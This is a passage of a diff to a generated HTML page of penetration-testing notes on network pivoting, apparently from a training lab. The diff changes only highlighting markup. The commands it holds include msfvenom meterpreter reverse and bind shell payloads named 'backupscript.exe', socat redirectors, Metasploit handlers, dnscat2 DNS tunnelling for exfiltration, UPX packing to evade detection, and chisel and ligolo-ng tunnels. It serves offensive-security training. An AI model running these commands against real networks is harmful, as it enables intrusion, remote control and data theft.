 <li>Socat will listen on port 8080 and redirect data to our attacker's port.Once our redirector is configured, we can create a payload that will connect back to our redirector, which is running on our Ubuntu server. We will also start a listener on our attack host because as soon as socat receives a connection from a target, it will redirect all the traffic to our attack host's listener, where we would be getting a shell.</li>
 <li>Create a reverse https shell-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom <span class="attr">-p</span> windows/x64/meterpreter/reverse_https LHOST=172.16.5.129 <span class="attr">-f</span> exe <span class="attr">-o</span> backupscript.exe LPORT=8080</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">msfvenom <span class="hljs-attr">-p</span> windows/x64/meterpreter/reverse_https LHOST=172.16.5.129 <span class="hljs-attr">-f</span> exe <span class="hljs-attr">-o</span> backupscript.exe LPORT=8080<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Setup a reverse https exploit/handle</li>
 </ul>
@@ -491,16 +491,16 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Similar to our socat's reverse shell redirector, we can also create a socat bind shell redirector. This is different from reverse shells that connect back from the Windows server to the Ubuntu server and get redirected to our attack host. In the case of bind shells, the Windows server will start a listener and bind to a particular port. We can create a bind shell payload for Windows and execute it on the Windows host. At the same time, we can create a socat redirector on the Ubuntu server, which will listen for incoming connections from a Metasploit bind handler and forward that to a bind shell payload on a Windows target.</li>
 <li>Creating a msfvenom bindshell-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom <span class="attr">-p</span> windows/x64/meterpreter/bind_tcp <span class="attr">-f</span> exe <span class="attr">-o</span> backupscript.exe LPORT=8443</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">msfvenom <span class="hljs-attr">-p</span> windows/x64/meterpreter/bind_tcp <span class="hljs-attr">-f</span> exe <span class="hljs-attr">-o</span> backupscript.exe LPORT=8443<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/65af20ff-72d9-499a-80a0-fe87599fdbf7'><img src="https://github.com/user-attachments/assets/65af20ff-72d9-499a-80a0-fe87599fdbf7" alt="image"></p>
 <ul>
 <li>Start a socat bind listener-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">socat TCP4-LISTEN:8080,fork TCP4:172.16.5.19:8443</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">socat TCP4-LISTEN:8080,fork TCP4:172.16.5.19:8443<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Setting up  bind multi handler-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/handler</span><br><span class="line">set payload windows/x64/meterpreter/bind_tcp</span><br><span class="line">set RHOST  10.129.210.63</span><br><span class="line">set LPORT 8080</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">use exploit/multi/handler<br>set payload windows/x64/meterpreter/bind_tcp<br>set RHOST  10.129.210.63<br>set LPORT 8080<br>run<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/aefa8a54-a210-410a-8a91-8d8f42ea10ff'><img src="https://github.com/user-attachments/assets/aefa8a54-a210-410a-8a91-8d8f42ea10ff" alt="image"></p>
 <ul>
 <li>Shell-:</li>
@@ -512,7 +512,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Syntax-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">socat TCP4-LISTEN:[listening port],fork TCP4:[internal-ip]:[internal-port]</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">socat TCP4-LISTEN:[listening port],fork TCP4:[internal-ip]:[internal-port]<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/0cb6ceae-0a09-42c4-83aa-ffd0e4084573'><img src="https://github.com/user-attachments/assets/0cb6ceae-0a09-42c4-83aa-ffd0e4084573" alt="image"></p>
 <hr>
 <h3 id="ssh-for-windows-plink-exe"><a href="#ssh-for-windows-plink-exe" class="headerlink" title="ssh-for-windows-plink-exe"></a>SSH for windows:- plink.exe</h3>
@@ -521,7 +521,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Plink, short for PuTTY Link, is a Windows command-line SSH tool that comes as a part of the PuTTY package when installed. Similar to SSH, Plink can also be used to create dynamic port forwards and SOCKS proxies. Before the Fall of 2018, Windows did not have a native ssh client included, so users would have to install their own. The tool of choice for many a sysadmin who needed to connect to other hosts was PuTTY.</li>
 <li>Incase a window host is our attack host.We can use ssh for dynamic port forwarding-:</li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">plink -ssh -D <span class="number">9050</span> ubuntu@<span class="number">10</span>.<span class="number">129</span>.<span class="number">15</span>.<span class="number">50</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd">plink -ssh -D <span class="hljs-number">9050</span> ubuntu@<span class="hljs-number">10</span>.<span class="hljs-number">129</span>.<span class="hljs-number">15</span>.<span class="hljs-number">50</span><br></code></pre></td></tr></table></figure>
 <hr>
 <h3 id="pivoting-with-sshuttle"><a href="#pivoting-with-sshuttle" class="headerlink" title="pivoting-with-sshuttle"></a>Pivoting with sshuttle</h3>
 <hr>
@@ -529,17 +529,17 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Sshuttle is another tool written in Python which removes the need to configure proxychains. However, this tool only works for pivoting over SSH and does not provide other options for pivoting over TOR or HTTPS proxy servers.Sshuttle can be extremely useful for automating the execution of iptables and adding pivot rules for the remote host. We can configure the Ubuntu server as a pivot point and route all of Nmap's network traffic with sshuttle using the example later in this section.</li>
 <li>Installing <code>sshuttle</code>-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> apt-get install sshuttle</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> apt-get install sshuttle<br></code></pre></td></tr></table></figure>
 <ul>
 <li>To use sshuttle, we specify the option -r to connect to the remote machine with a username and password. Then we need to include the network or IP we want to route through the pivot host, in our case, is the network 172.16.5.0/23.</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> sshuttle <span class="attr">-r</span> ubuntu@10.129.202.64 172.16.5.0/23 <span class="attr">-v</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> sshuttle <span class="hljs-attr">-r</span> ubuntu@10.129.202.64 172.16.5.0/23 <span class="hljs-attr">-v</span><br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b83150d7-ae82-41b4-b9c5-ce99598826d5'><img src="https://github.com/user-attachments/assets/b83150d7-ae82-41b4-b9c5-ce99598826d5" alt="image"></p>
 <ul>
 <li>Routing is done through ip-tables.</li>
 <li>Nmap-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -v -sV -p3389 172.16.5.19 -A -Pn</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">nmap -v -sV -p3389 172.16.5.19 -A -Pn<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/d0a9de1a-b560-415f-81c7-042c47893eaa'><img src="https://github.com/user-attachments/assets/d0a9de1a-b560-415f-81c7-042c47893eaa" alt="image"></p>
 <ul>
 <li>Rdp access-:</li>
@@ -571,37 +571,37 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <p>We can use netsh.exe to forward all data received on a specific port (say 8080) to a remote host on a remote port. This can be performed using the below command.</p>
 </li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">netsh.exe interface portproxy add v4tov4 listenport=<span class="number">8080</span> listenaddress=<span class="number">10</span>.<span class="number">129</span>.<span class="number">42</span>.<span class="number">198</span> connectport=<span class="number">3389</span> connectaddress=<span class="number">172</span>.<span class="number">16</span>.<span class="number">5</span>.<span class="number">25</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd">netsh.exe interface portproxy add v4tov4 listenport=<span class="hljs-number">8080</span> listenaddress=<span class="hljs-number">10</span>.<span class="hljs-number">129</span>.<span class="hljs-number">42</span>.<span class="hljs-number">198</span> connectport=<span class="hljs-number">3389</span> connectaddress=<span class="hljs-number">172</span>.<span class="hljs-number">16</span>.<span class="hljs-number">5</span>.<span class="hljs-number">25</span><br></code></pre></td></tr></table></figure>
 <ul>
 <li>Confirm port-forwarding with-:</li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">netsh.exe interface portproxy show v4tov4</span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd">netsh.exe interface portproxy show v4tov4<br></code></pre></td></tr></table></figure>
 <hr>
 <h3 id="portforwarding-with-dnscat"><a href="#portforwarding-with-dnscat" class="headerlink" title="portforwarding-with-dnscat"></a>Portforwarding with dnscat</h3>
 <hr>
 <ul>
 <li>Installing dnscat2-:</li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">git clone https://github.com/iagox86/dnscat2.git</span><br><span class="line"><span class="built_in">cd</span> dnscat2/server/</span><br><span class="line">sudo gem install bundler</span><br><span class="line">sudo bundle install</span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs cmd">git clone https://github.com/iagox86/dnscat2.git<br><span class="hljs-built_in">cd</span> dnscat2/server/<br>sudo gem install bundler<br>sudo bundle install<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/a19e95d8-4402-4311-8eff-818a54323133'><img src="https://github.com/user-attachments/assets/a19e95d8-4402-4311-8eff-818a54323133" alt="image"></p>
 <ul>
 <li>Dnscat2 is a tunneling tool that uses DNS protocol to send data between two hosts. It uses an encrypted Command-&amp;-Control (C&amp;C or C2) channel and sends data inside TXT records within the DNS protocol. Usually, every active directory domain environment in a corporate network will have its own DNS server, which will resolve hostnames to IP addresses and route the traffic to external DNS servers participating in the overarching DNS system. However, with dnscat2, the address resolution is requested from an external server. When a local DNS server tries to resolve an address, data is exfiltrated and sent over the network instead of a legitimate DNS request. Dnscat2 can be an extremely stealthy approach to exfiltrate data while evading firewall detections which strip the HTTPS connections and sniff the traffic. For our testing example, we can use dnscat2 server on our attack host, and execute the dnscat2 client on another Windows host.</li>
 <li>Setting up the server-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> ruby dnscat2.rb <span class="attr">--dns</span> host=[your ip],port=53,domain=[domain name] <span class="attr">--no-cache</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> ruby dnscat2.rb <span class="hljs-attr">--dns</span> host=[your ip],port=53,domain=[domain name] <span class="hljs-attr">--no-cache</span><br></code></pre></td></tr></table></figure>
 <ul>
 <li>Cloning dnscat2-powershell to the Attack Host</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">git <span class="built_in">clone</span> https://github.com/lukebaggett/dnscat2-powershell.git</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">git <span class="hljs-built_in">clone</span> https://github.com/lukebaggett/dnscat2-powershell.git<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Import dnscat ps1 script-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Import-Module .\dnscat2.ps1</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">Import-Module .\dnscat2.ps1<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b990b509-3714-486e-980f-aa80717ae3a3'><img src="https://github.com/user-attachments/assets/b990b509-3714-486e-980f-aa80717ae3a3" alt="image"></p>
 <ul>
 <li>Establish tunneling with-:</li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Start</span>-Dnscat2 -DNSserver [dns&#x27;ip] -Domain [domain] -PreSharedSecret [secret] -Exec <span class="built_in">cmd</span> </span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd"><span class="hljs-built_in">Start</span>-Dnscat2 -DNSserver [dns&#x27;ip] -Domain [domain] -PreSharedSecret [secret] -Exec <span class="hljs-built_in">cmd</span> <br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b3cb5adc-3757-4035-862e-ac0be35f5425'><img src="https://github.com/user-attachments/assets/b3cb5adc-3757-4035-862e-ac0be35f5425" alt="image"></p>
 <ul>
 <li>Use <code>?</code> to list commands-:</li>
@@ -610,7 +610,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Interact with the established session with-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">window -i 1</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs dnscat">window -i 1<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/17e2a137-db46-43ec-b5bb-080bd4a792f3'><img src="https://github.com/user-attachments/assets/17e2a137-db46-43ec-b5bb-080bd4a792f3" alt="image"></p>
 <ul>
 <li>Shell-:</li>
@@ -623,27 +623,27 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Chisel is a TCP/UDP-based tunneling tool written in Go that uses HTTP to transport data that is secured using SSH. Chisel can create a client-server tunnel connection in a firewall restricted environment. Let us consider a scenario where we have to tunnel our traffic to a webserver on the 172.16.5.0/23 network (internal network). We have the Domain Controller with the address 172.16.5.19. This is not directly accessible to our attack host since our attack host and the domain controller belong to different network segments. However, since we have compromised the Ubuntu server, we can start a Chisel server on it that will listen on a specific port and forward our traffic to the internal network through the established tunnel.</li>
 <li>Setting up Chisel-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">git <span class="built_in">clone</span> https://github.com/jpillora/chisel.git</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">git <span class="hljs-built_in">clone</span> https://github.com/jpillora/chisel.git<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Shrinking chisel size to prevent detection based on ippsec's idea, use <a target="_blank" rel="noopener" href="https://github.com/upx/upx/releases/">upx</a></li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">upx brute chisel</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">upx brute chisel<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/615624d1-eac3-4e35-b211-dac4746a8dec'><img src="https://github.com/user-attachments/assets/615624d1-eac3-4e35-b211-dac4746a8dec" alt="image"></p>
 <ul>
 <li>Running a server on the pivot host-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./chisel server <span class="attr">-v</span> <span class="attr">-p</span> 1234 <span class="attr">--socks5</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">./chisel server <span class="hljs-attr">-v</span> <span class="hljs-attr">-p</span> 1234 <span class="hljs-attr">--socks5</span><br></code></pre></td></tr></table></figure>
 <ul>
 <li>The Chisel listener will listen for incoming connections on port 1234 using SOCKS5 (--socks5) and forward it to all the networks that are accessible from the pivot host. In our case, the pivot host has an interface on the 172.16.5.0/23 network, which will allow us to reach hosts on that network.</li>
 <li>Then,We start a client server on our attack host and connect it to the pivot server.</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./chisel client <span class="attr">-v</span> 10.129.202.64:1234 [port]:socks</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">./chisel client <span class="hljs-attr">-v</span> 10.129.202.64:1234 [port]:socks<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/8fd7d777-36a7-4334-b252-f71b0d34f591'><img src="https://github.com/user-attachments/assets/8fd7d777-36a7-4334-b252-f71b0d34f591" alt="image"></p>
 <ul>
 <li>As you can see in the above output, the Chisel client has created a TCP/UDP tunnel via HTTP secured using SSH between the Chisel server and the client and has started listening on port 1080.</li>
 <li>Add to proxychains.conf</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">socks5 127.0.0.1 1080</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs conf">socks5 127.0.0.1 1080<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/08f29206-a665-435c-b4c3-3e57b045c44d'><img src="https://github.com/user-attachments/assets/08f29206-a665-435c-b4c3-3e57b045c44d" alt="image"></p>
 <ul>
 <li>Testing it with proxychains and <code>nmap</code>-:</li>
@@ -657,12 +657,12 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>When CHisel is in <code>--reverse</code> mode, the option <code>R:socks</code> is used to indicate reverse on our attack host.Reverse remotes specifying R:socks will listen on the server's default socks port (1080) and terminate the connection at the client's internal SOCKS5 proxy.</li>
 <li>Starting the server requires <code>--reverse</code>-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> ./chisel server <span class="attr">--reverse</span> <span class="attr">-v</span> <span class="attr">-p</span> 1234 <span class="attr">--socks5</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> ./chisel server <span class="hljs-attr">--reverse</span> <span class="hljs-attr">-v</span> <span class="hljs-attr">-p</span> 1234 <span class="hljs-attr">--socks5</span><br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/4816980e-cdec-471f-895e-7289185f0311'><img src="https://github.com/user-attachments/assets/4816980e-cdec-471f-895e-7289185f0311" alt="image"></p>
 <ul>
 <li>Client[Pivot host],don't forget to specify socks5 port with <code>R:[port]:socks</code>-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./chisel client <span class="attr">-v</span> 10.10.15.4:1234 R:1080:socks</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">./chisel client <span class="hljs-attr">-v</span> 10.10.15.4:1234 R:1080:socks<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/d7bbc5b0-bf9f-42ec-92c4-fb12c41811c7'><img src="https://github.com/user-attachments/assets/d7bbc5b0-bf9f-42ec-92c4-fb12c41811c7" alt="image"></p>
 <ul>
 <li>Set proxychains</li>
@@ -680,12 +680,12 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Link to the binaries:<a target="_blank" rel="noopener" href="https://www.proxifier.com/download/#win-tab">Proxifier</a> and <a target="_blank" rel="noopener" href="https://github.com/nccgroup/SocksOverRDP/releases">SocksoverRDPx64binaries</a>.For <code>Proxifier</code>,use <code>ProxifierPE.zip</code></li>
 <li>Unzipping with powershell-:</li>
 </ul>
-<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Expand-Archive</span> <span class="literal">-Path</span> <span class="string">&quot;C:\path\to\your\file.zip&quot;</span> <span class="literal">-DestinationPath</span> <span class="string">&quot;C:\path\to\destination&quot;</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs powershell"><span class="hljs-built_in">Expand-Archive</span> <span class="hljs-literal">-Path</span> <span class="hljs-string">&quot;C:\path\to\your\file.zip&quot;</span> <span class="hljs-literal">-DestinationPath</span> <span class="hljs-string">&quot;C:\path\to\destination&quot;</span><br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/9dcb737d-4648-44b4-b2f2-d0549f22e1a7'><img src="https://github.com/user-attachments/assets/9dcb737d-4648-44b4-b2f2-d0549f22e1a7" alt="image"></p>
 <ul>
 <li>Loading SocksOverRDP.dll using regsvr32.exe-:</li>
 </ul>
-<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">regsvr32.exe SocksOverRDP<span class="literal">-Plugin</span>.dll</span><br></pre></td></tr></table></figure>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs powershell">regsvr32.exe SocksOverRDP<span class="hljs-literal">-Plugin</span>.dll<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Note that the shell has to be an admin one unless you'll get an error-:</li>
 </ul>
@@ -705,7 +705,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Base64 encode it with this <a target="_blank" rel="noopener" href="https://www.browserling.com/tools/file-to-base64">site</a></li>
 <li>Save it in a file</li>
-<li>Use <code>certutil.exe</code> to decode it<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">certutil -decode upload.txt upload.zip</span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/abe331c8-bbfc-4cbc-92d4-0779cf22950a'><img src="https://github.com/user-attachments/assets/abe331c8-bbfc-4cbc-92d4-0779cf22950a" alt="image"></li>
+<li>Use <code>certutil.exe</code> to decode it<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd">certutil -decode upload.txt upload.zip<br></code></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/abe331c8-bbfc-4cbc-92d4-0779cf22950a'><img src="https://github.com/user-attachments/assets/abe331c8-bbfc-4cbc-92d4-0779cf22950a" alt="image"></li>
 </ul>
 </li>
 <li>
@@ -736,7 +736,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Setting up ligolo-ng by setting its interface-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> ip tuntap add user root mode tun ligolo</span><br><span class="line"><span class="built_in">sudo</span> ip <span class="built_in">link</span> <span class="built_in">set</span> ligolo up</span><br><span class="line"></span><br><span class="line"><span class="comment"># You can also add a custom ip as seen in box `Messenger` by hacksmarter</span></span><br><span class="line"><span class="built_in">sudo</span> ip route add 240.0.0.1 dev ligolo</span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/b1193534-3f09-4973-bec0-1800ddcb6ea2'><img width="872" height="721" alt="image" src="https://github.com/user-attachments/assets/b1193534-3f09-4973-bec0-1800ddcb6ea2" />
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> ip tuntap add user root mode tun ligolo<br><span class="hljs-built_in">sudo</span> ip <span class="hljs-built_in">link</span> <span class="hljs-built_in">set</span> ligolo up<br><br><span class="hljs-comment"># You can also add a custom ip as seen in box `Messenger` by hacksmarter</span><br><span class="hljs-built_in">sudo</span> ip route add 240.0.0.1 dev ligolo<br></code></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/b1193534-3f09-4973-bec0-1800ddcb6ea2'><img width="872" height="721" alt="image" src="https://github.com/user-attachments/assets/b1193534-3f09-4973-bec0-1800ddcb6ea2" />
 <p class='item-img' data-src='https://github.com/user-attachments/assets/ace3845c-a46b-4874-901c-00dcef6393a4'><img src="https://github.com/user-attachments/assets/ace3845c-a46b-4874-901c-00dcef6393a4" alt="image"></p>
 <ul>
 <li>This proxy file facilitates the establishment of a connection through Ligolo, enabling us to execute subsequent pivoting actions.</li>
@@ -747,7 +747,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Transfer <code>agent.exe</code> to the target with iwr</li>
 <li>To start the agent,use-:</li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./agent.exe -connect [ip]:<span class="number">11601</span> -ignore-cert</span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd">./agent.exe -connect [ip]:<span class="hljs-number">11601</span> -ignore-cert<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Upon executing the specified command, a Ligolo session is initiated. Subsequently, employ the ‘session’ command, opting for ‘1’ to access the active session.</li>
 </ul>
@@ -759,7 +759,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Single pivoting with <code>ligolo-ng</code>,To start the idea of pivoting to internal network, use the commands below to add the ip route-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> ip route add 172.16.0.0/16 dev ligolo</span><br><span class="line"><span class="built_in">sudo</span> ip route list</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">sudo</span> ip route add 172.16.0.0/16 dev ligolo<br><span class="hljs-built_in">sudo</span> ip route list<br></code></pre></td></tr></table></figure>
